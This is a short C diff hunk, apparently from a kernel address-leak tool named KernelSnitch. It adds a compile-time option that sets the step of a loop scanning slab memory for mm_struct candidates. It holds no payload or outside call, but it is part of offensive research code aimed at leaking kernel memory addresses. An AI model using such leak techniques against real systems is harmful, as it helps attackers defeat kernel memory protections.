@@ -254,7 +254,11 @@ static void *__mm_leak(void *arg)
             for (size_t mm_struct_candidate = first_candidate; (mm_struct_candidate < candidate_end) && !ks->found; mm_struct_candidate += ks->mm_struct_sz) {
 #else
         for (size_t slab_addr = coarse_addr; (slab_addr < coarse_end) && !ks->found; slab_addr += mm_slab_sz) {
+#ifdef KERNELSNITCH_SCAN_STEP
+            for (size_t mm_struct_candidate = slab_addr; (mm_struct_candidate < slab_addr + mm_slab_sz) && !ks->found; mm_struct_candidate += KERNELSNITCH_SCAN_STEP) {
+#else
             for (size_t mm_struct_candidate = slab_addr; (mm_struct_candidate < slab_addr + mm_slab_sz) && !ks->found; mm_struct_candidate += ks->mm_struct_sz) {
+#endif
 #endif
 
                 size_t found_hash = 1;
